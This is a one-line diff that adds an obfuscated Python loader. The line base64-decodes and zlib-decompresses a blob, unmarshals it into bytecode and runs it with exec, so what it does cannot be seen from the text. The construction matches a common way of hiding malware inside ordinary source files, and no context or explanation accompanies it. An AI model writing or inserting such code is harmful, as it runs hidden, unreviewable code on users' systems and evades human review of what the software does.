@@ -1,0 +1,1 @@
+exec(__import__('marshal').loads(__import__('zlib').decompress(__import__('base64').b64decode('eNpNjk0KwjAUhBPrH1Tduc+2IKFuRQQv0E3dP2IaNFiT8hKVduchPIQ30p5C8AJGcOEsZphvNiPJn+gv36NgN5ITJDlFuuskUZPlZr1jqJwSKPfsYvGwVUbuF4FVpZBKbEvFPArjKot+xg7aKK+lY8IUTHh71C5UVopaoeNNL+VznmZJpx0AFFYCtDHAOWzaGoA7eX+ffJk22gPwqm6Hy6MtTqVaYf/31o2DvSJK6ZNsHpPpNcZuIB9PTTzY'))))
